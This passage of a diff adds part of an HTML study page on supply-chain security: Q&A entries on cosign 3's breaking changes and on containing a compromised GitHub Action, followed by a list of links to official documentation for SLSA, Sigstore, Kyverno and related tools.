+            <div class="q">Q11: What changed in cosign 3 that could break an existing pipeline?</div>
+            <div class="a">
+                <p>Behaviour that was opt-in in cosign 2.6 became the default: signatures are written in the standardized Sigstore <strong>bundle</strong> format, stored as <strong>OCI 1.1 referrers</strong> instead of <code>.sig</code> tags, and service URLs come from Sigstore's signing config via TUF. Anything that looked for <code>sha256-....sig</code> tags, or copied signatures by tag between registries, needs updating (use a copy tool that follows OCI referrers, for example <code>oras cp --recursive</code>). cosign 3.1 then deprecated a set of legacy flags for removal in v4. Verifiers that understand bundles (current Kyverno and policy-controller) keep working, and old signatures still verify.</p>
+            </div>
+        </div>
+
+        <div class="qa">
+            <div class="q">Q12: How would you contain a compromised third-party GitHub Action?</div>
+            <div class="a">
+                <p>Find every reference across the organization, block or pin it to a known-good SHA, and identify runs that executed the bad version during the window. Rotate every secret those jobs could reach, all at once (non-atomic rotation is how the Trivy attacker kept access), audit cloud logs for use of those credentials, look for persistence such as new repositories, deploy keys or tokens, and rebuild and re-sign any artifact produced in the window. Then reduce the blast radius for next time: SHA pins, OIDC instead of stored keys, least-privilege tokens and egress blocking.</p>
+            </div>
+        </div>
+
+        <!-- ============================================ -->
+        <!-- 11. Official Documentation -->
+        <!-- ============================================ -->
+        <h2 id="official-documentation">11. Official Documentation</h2>
+
+        <ul>
+            <li><a href="https://slsa.dev/spec/v1.2/">SLSA v1.2 specification</a>: Build and Source track levels, provenance format, threat model</li>
+            <li><a href="https://docs.github.com/en/actions/how-tos/secure-your-work/use-artifact-attestations/use-artifact-attestations">Using artifact attestations (GitHub Docs)</a>: permissions, attest steps for images and SBOMs, verification</li>
+            <li><a href="https://cli.github.com/manual/gh_attestation_verify">gh attestation verify</a>: every flag, including <code>--signer-workflow</code> and <code>--predicate-type</code></li>
+            <li><a href="https://github.com/sigstore/cosign/releases">cosign releases</a>: release notes for the v3 bundle default, OCI referrers and v4 deprecations</li>
+            <li><a href="https://docs.sigstore.dev/policy-controller/overview/">Sigstore policy-controller</a>: ClusterImagePolicy, namespace opt-in, warn mode, no-match policy</li>
+            <li><a href="https://kyverno.io/docs/policy-types/image-validating-policy/">Kyverno ImageValidatingPolicy</a>: attestors, attestations, digest settings and CEL verification functions</li>
+            <li><a href="https://kyverno.io/docs/guides/migration-to-cel/">Kyverno: migrating to CEL policies</a>: mapping legacy <code>verifyImages</code> rules to the 1.20 policy types</li>
+            <li><a href="https://kubernetes.io/docs/reference/access-authn-authz/validating-admission-policy/">Kubernetes ValidatingAdmissionPolicy</a>: CEL validations, variables, bindings and validation actions</li>
+            <li><a href="https://docs.stepsecurity.io/github-actions/harden-runner">StepSecurity Harden-Runner</a>: audit and block egress policies and the recommended allow-list</li>
+            <li><a href="https://github.com/aquasecurity/trivy/security/advisories/GHSA-69fq-xp46-6x23">Trivy ecosystem compromise advisory</a>: March 2026 timeline, affected versions and remediation</li>
+        </ul>
+
+        <p>Related pages: <a href="cicd.html">CI/CD &amp; Pipelines</a> · <a href="secrets-management.html">Secrets Management</a> · <a href="../containers/docker.html">Docker</a> · <a href="../kubernetes-core/security.html">Kubernetes Security</a></p>
+
+        <!-- Footer -->
+        <div id="footer"></div>
+
+    </div>
+
+</body>
+</html>
